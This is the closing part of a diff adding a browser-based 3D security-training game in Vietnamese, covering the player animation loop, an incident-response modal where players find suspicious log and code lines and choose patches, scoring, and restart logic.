+    player.rotation.y += d*Math.min(1, dt*12);
+    walkT += dt*10;
+  } else walkT *= .8;
+  const sw = len > 0 ? Math.sin(walkT)*.7 : 0;
+  P.legs[0].rotation.x = sw; P.legs[1].rotation.x = -sw;
+  P.arms[0].rotation.x = -sw*.8; P.arms[1].rotation.x = sw*.8;
+  player.position.y = len > 0 ? Math.abs(Math.sin(walkT))*.06 : 0;
+
+  // Bot bay theo
+  const bx = player.position.x-.9, bz = player.position.z-.3, by = 2.3+(REDUCED ? 0 : Math.sin(time*2.2)*.12);
+  bot.position.x += (bx-bot.position.x)*dt*3; bot.position.z += (bz-bot.position.z)*dt*3; bot.position.y += (by-bot.position.y)*dt*4;
+  bot.lookAt(player.position.x, 1.8, player.position.z+2);
+
+  // Máy đang báo động
+  near = null;
+  for (const st of stations) {
+    if (st.marker) {
+      st.marker.children[0].rotation.y = time*2;
+      st.marker.children[0].position.y = REDUCED ? 0 : Math.sin(time*3)*.12;
+      const pulse = .5+.5*Math.sin(time*6);
+      st.marker.userData.light.intensity = 1.2+pulse*1.8;
+      st.marker.userData.ring.material.opacity = .35+pulse*.5;
+      st.marker.userData.ring.scale.setScalar(1+pulse*.12);
+      if (player.position.distanceTo(st.front) < 1.9) near = st;
+    }
+  }
+  // Đèn LED nhấp nháy
+  for (let i = 0; i < 10; i++) {
+    const st = allLeds[Math.random()*allLeds.length|0], l = st.leds[Math.random()*st.leds.length|0];
+    if (st.state === 'alert') l.color.setHex(Math.random() < .5 ? 0xff5d5d : 0x5a1616);
+    else if (!st.desk) l.color.setHex(Math.random() < .25 ? 0x14352a : Math.random() < .2 ? 0x5cd6e0 : 0x56d68b);
+  }
+  // Hạt
+  for (let i = bursts.length-1; i >= 0; i--) {
+    const b = bursts[i], a = b.pts.geometry.attributes.position;
+    for (let j = 0; j < a.count; j++) {
+      b.vel[j*3+1] -= 9*dt;
+      a.array[j*3] += b.vel[j*3]*dt; a.array[j*3+1] += b.vel[j*3+1]*dt; a.array[j*3+2] += b.vel[j*3+2]*dt;
+    }
+    a.needsUpdate = true; b.life -= dt; b.pts.material.opacity = Math.max(0, b.life);
+    if (b.life <= 0) { scene.remove(b.pts); b.pts.geometry.dispose(); bursts.splice(i, 1); }
+  }
+  // Lời nhắc tương tác
+  const pr = $('prompt');
+  if (near && !busy()) { pr.style.display = 'block'; $('promptBtn').innerHTML = '<kbd>E</kbd>Kiểm tra '+near.name; }
+  else pr.style.display = 'none';
+
+  const want = player.position.clone().add(camOff);
+  camera.position.lerp(want, Math.min(1, dt*4));
+  camera.lookAt(camera.position.x-camOff.x, 1.1, camera.position.z-camOff.z);
+  renderer.render(scene, camera);
+  requestAnimationFrame(tick);
+}
+
+/* ============================================================
+   6. CỬA SỔ SỰ CỐ
+   ============================================================ */
+function openModal(st){
+  const i = INCIDENTS.findIndex(x => x.host === st.name);
+  if (i < 0) return;
+  openInc = i; target = null; pending = null;
+  for (const k in keys) keys[k] = false;
+  if (!prog[i]) prog[i] = {step:0, ok:false, fb:null, pick:-1, patch:-1, wrong:0};
+  $('modal').classList.add('on'); render();
+}
+function closeModal(){
+  $('modal').classList.remove('on'); openInc = -1; clearTimeout(replayT);
+  if (S.solved.length === INCIDENTS.length) setTimeout(showOutro, 900);
+}
+function codeBlock(lines, act, p, answers){
+  return '<div class="code">'+lines.map((l, i) => {
+    const idx = act === 'code' ? i+1 : i;
+    const cls = p.pick === idx ? (p.ok ? ' hit' : ' miss') : (p.ok && answers.includes(idx) ? ' hit' : '');
+    return '<button type="button" class="ln'+cls+'" data-act="'+act+'" data-i="'+idx+'"'+(p.ok ? ' disabled' : '')+'><span class="no">'+(i+1)+'</span><code>'+(act === 'code' ? hl(l) : esc(l))+'</code></button>';
+  }).join('')+'</div>';
+}
+function staticCode(src){
+  return '<div class="code">'+src.split('\n').map(l => '<div class="ln"><code>'+hl(l)+'</code></div>').join('')+'</div>';
+}
+let replayT;
+function render(){
+  const inc = INCIDENTS[openInc], p = prog[openInc];
+  let h = '<div class="win"><header><span class="sev">'+inc.sev+'</span><h2 id="mTitle">'+esc(inc.title)+'<small>'+inc.host+'</small></h2><button type="button" class="x" data-act="close" aria-label="Đóng">✕</button></header>';
+  h += '<div class="steps">'+STEPS.map((s, i) => '<span class="'+(i < p.step ? 'done' : i === p.step ? 'cur' : '')+'">'+s+'</span>').join('')+'</div><div class="body">';
+  const fb = p.fb ? '<div class="fb '+(p.fb.ok ? 'ok' : 'no')+'">'+esc(p.fb.text)+'</div>' : '';
+  const next = p.ok ? '<div class="row"><button type="button" class="primary" data-act="next">Tiếp tục</button></div>' : '';
+  if (p.step === 0) {
+    h += '<p class="brief">'+esc(inc.brief)+'</p><p class="ask">'+esc(inc.logAsk)+'</p>'+codeBlock(inc.logs, 'log', p, inc.logAnswer)+fb+next;
+  } else if (p.step === 1) {
+    h += '<p class="ask">'+esc(inc.codeAsk)+'</p>'+codeBlock(inc.code.split('\n'), 'code', p, inc.codeAnswer)+fb+next;
+  } else if (p.step === 2) {
+    h += '<p class="ask">Chọn bản vá để triển khai lên '+inc.host+'.</p><div class="patches">'+inc.patches.map((pt, i) =>
+      '<button type="button" class="patch'+(p.patch === i ? ' sel' : '')+'" data-act="patch" data-i="'+i+'"><b>'+String.fromCharCode(65+i)+'. '+esc(pt.name)+'</b>'+staticCode(pt.code)+'</button>').join('')+'</div>'+
+      '<div class="row"><button type="button" class="primary" data-act="deploy"'+(p.patch < 0 ? ' disabled' : '')+'>Triển khai bản vá</button></div>';
+  } else {
+    const pt = inc.patches[p.patch], good = !!pt.good;
+    h += '<p class="brief">Đã triển khai bản vá '+String.fromCharCode(65+p.patch)+'. Hệ thống đang phát lại traffic để kiểm tra:</p><div class="replay">'+inc.replay.map((r, i) =>
+      '<div class="rq"><span class="tag '+r[0]+'">'+KIND[r[0]]+'</span><code>'+esc(r[1])+'</code><span class="out '+(pt.out[i][1] ? 'ok' : 'ng')+'">'+(pt.out[i][1] ? '✓ ' : '✗ ')+esc(pt.out[i][0])+'</span></div>').join('')+'</div>';
+    h += '<div class="result"><div class="fb '+(good ? 'ok' : 'no')+'">'+esc(pt.verdict)+'</div>';
+    if (good) {
+      h += '<div class="lesson"><h3>'+esc(inc.lesson.title)+'</h3><ul>'+inc.lesson.points.map(x => '<li>'+esc(x)+'</li>').join('')+'</ul></div>'+
+        '<div class="row"><span class="reward">+'+rewardXp(p)+' XP · +50 credit</span><button type="button" class="primary" data-act="finish">Đóng ticket</button></div>';
+    } else h += '<div class="row"><button type="button" class="primary" data-act="retry">Rollback và chọn lại</button></div>';
+    h += '</div>';
+  }
+  $('modal').innerHTML = h+'</div></div>';
+  if (p.step === 3) {
+    const rows = $('modal').querySelectorAll('.rq'), res = $('modal').querySelector('.result');
+    const gap = REDUCED ? 0 : 650;
+    let i = 0;
+    (function show(){
+      if (i < rows.length) { rows[i++].classList.add('on'); replayT = setTimeout(show, gap); }
+      else { res.classList.add('on'); res.scrollIntoView({block:'nearest'}); }
+    })();
+  } else {
+    const f = $('modal').querySelector('[data-act="next"]'); if (f) f.focus();
+  }
+}
+const rewardXp = p => Math.max(40, 100-p.wrong*15);
+
+$('modal').addEventListener('click', e => {
+  const b = e.target.closest('[data-act]'); if (!b) return;
+  const inc = INCIDENTS[openInc], p = prog[openInc], i = +b.dataset.i, act = b.dataset.act;
+  if (act === 'close') return closeModal();
+  if (act === 'log' || act === 'code') {
+    const ans = act === 'log' ? inc.logAnswer : inc.codeAnswer;
+    p.pick = i;
+    if (ans.includes(i)) { p.ok = true; p.fb = {ok:true, text:act === 'log' ? inc.logOk : inc.codeOk}; }
+    else {
+      p.wrong++; penalty(4);
+      const hint = act === 'log' ? (inc.logHint || {})[i] : (inc.near || {})[i];
+      p.fb = {ok:false, text:hint || (act === 'log' ? 'Dòng này là hoạt động bình thường. Hãy tìm request có tham số hoặc kết quả khác hẳn các dòng còn lại.' : 'Chưa đúng. Hãy lần theo đường đi của dữ liệu từ bên ngoài vào tới nơi nó được sử dụng.')};
+    }
+  }
+  if (act === 'next') { p.step++; p.ok = false; p.fb = null; p.pick = -1; }
+  if (act === 'patch') p.patch = i;
+  if (act === 'deploy' && p.patch >= 0) {
+    p.step = 3;
+    if (!inc.patches[p.patch].good) { p.wrong++; penalty(10); }
+  }
+  if (act === 'retry') { p.step = 2; p.patch = -1; clearTimeout(replayT); }
+  if (act === 'finish') return solve(openInc);
+  render();
+});
+
+function solve(i){
+  const inc = INCIDENTS[i], st = stationOf(inc);
+  if (!S.solved.includes(inc.id)) {
+    S.solved.push(inc.id); S.xp += rewardXp(prog[i]); S.coin += 50;
+    setState(st, 'fixed');
+    burst(new T.Vector3(st.group.position.x, st.top-.6, st.group.position.z+.6), 0x56d68b);
+    burst(player.position.clone().setY(2), 0xf2a541);
+    toast('Đã vá '+inc.host, inc.lesson.title+' đã được xử lý.', true);
+  }
+  active = -1; hud(); closeModal();
+  if (S.solved.length < INCIDENTS.length) setTimeout(raise, 2600);
+}
+function raise(){
+  const i = INCIDENTS.findIndex(x => !S.solved.includes(x.id));
+  if (i < 0 || active >= 0) return;
+  active = i; setState(stationOf(INCIDENTS[i]), 'alert'); hud();
+  toast('Cảnh báo '+INCIDENTS[i].sev+' trên '+INCIDENTS[i].host, INCIDENTS[i].title);
+}
+function showOutro(){
+  if (modalOpen()) return;
+  $('rank').textContent = S.stab >= 90 ? 'Hệ thống vững như bàn thạch' : S.stab >= 70 ? 'Hệ thống qua đêm an toàn' : 'Hệ thống sống sót, hơi chật vật';
+  $('outroMsg').textContent = 'Bạn đã xử lý '+INCIDENTS.length+' sự cố: '+INCIDENTS.map(x => x.lesson.title).join(', ')+'. Mỗi lựa chọn sai đã trừ vào độ ổn định.';
+  $('oXp').textContent = S.xp; $('oCoin').textContent = S.coin; $('oStab').textContent = S.stab+'%';
+  $('outro').classList.add('on'); $('againBtn').focus();
+}
+
+/* ============================================================
+   7. KHỞI ĐỘNG
+   ============================================================ */
+$('startBtn').onclick = () => { S.started = true; $('intro').classList.remove('on'); setTimeout(raise, 1400); };
+$('againBtn').onclick = () => {
+  Object.assign(S, {solved:[], xp:0, coin:0, stab:100});
+  for (const k in prog) delete prog[k];
+  stations.forEach(s => setState(s, 'idle')); active = -1;
+  player.position.set(0, 0, 5);
+  $('outro').classList.remove('on'); hud(); setTimeout(raise, 1200);
+};
+function start(d){
+  if (d && d.started) {
+    S.started = true; S.solved = (d.solved || []).filter(id => INCIDENTS.some(x => x.id === id));
+    S.xp = d.xp|0; S.coin = d.coin|0; S.stab = d.stab == null ? 100 : d.stab|0;
+    S.solved.forEach(id => setState(stationOf(INCIDENTS.find(x => x.id === id)), 'fixed'));
+    $('intro').classList.remove('on');
+    if (S.solved.length === INCIDENTS.length) showOutro(); else setTimeout(raise, 800);
+  }
+  hud();
+  requestAnimationFrame(tick);
+}
+const hot = window.claude && window.claude.hot;
+if (hot && hot.snapshot) hot.snapshot(() => S);
+if (hot && hot.ready) hot.ready(start); else start((hot && hot.data) || {});
+</script>
+</body>
+</html>
